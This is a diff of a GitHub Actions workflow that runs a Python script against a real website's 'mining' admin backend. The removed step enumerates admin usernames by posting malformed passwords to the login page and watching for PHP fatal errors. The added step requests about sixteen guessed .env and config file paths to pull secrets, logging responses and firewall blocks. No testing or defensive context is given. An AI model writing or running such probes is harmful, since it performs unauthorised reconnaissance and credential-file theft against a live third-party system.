@@ -3,14 +3,13 @@ on:
   workflow_dispatch:
 jobs:
   quick:
-    runs-on: ubuntu-latest
     steps:
-      - name: users
+      - name: envs
         run: |
           python3 - <<'PY'
           import requests
-          U='https://mining.aipopo.click/admin/login.php'
-          us=['admin','administrator','root','superadmin','manager','operator','finance','system','mining','aipopo','cryptomine','admin1','admin888','admin666','admin123','test','demo','user','editor','staff','boss','ceo','owner','webmaster','master','support','service','api','backend','panel']
-          for u in us:
-            r=requests.post(U,data={'username':u,'password[]':'x'},timeout=10); print('UOR',u,'FATAL' if 'Fatal error' in r.text else 'no',flush=True)
+          B='https://mining.aipopo.click'; ps=['/backend/config/.env.example','/backend/config/.env.local','/backend/config/.env.prod','/backend/config/.env.production','/backend/config/.env.dev','/backend/config/.env.dist','/backend/config/.env.sample','/backend/config/.env.default','/backend/config/env.example','/backend/config/config.env','/backend/config/database.env','/backend/.env.example','/backend/.env.local','/backend/.env.production','/backend/config/env.txt','/backend/config/database.txt']
+          for p in ps:
+            r=requests.get(B+p,timeout=10); sp=('CryptoMine' in r.text or len(r.content)==5075)
+            print('ENV',p,r.status_code,len(r.content),'SPA' if sp else ('WAF' if '网站防火墙' in r.text else repr(r.text[:200])),flush=True)
           PY
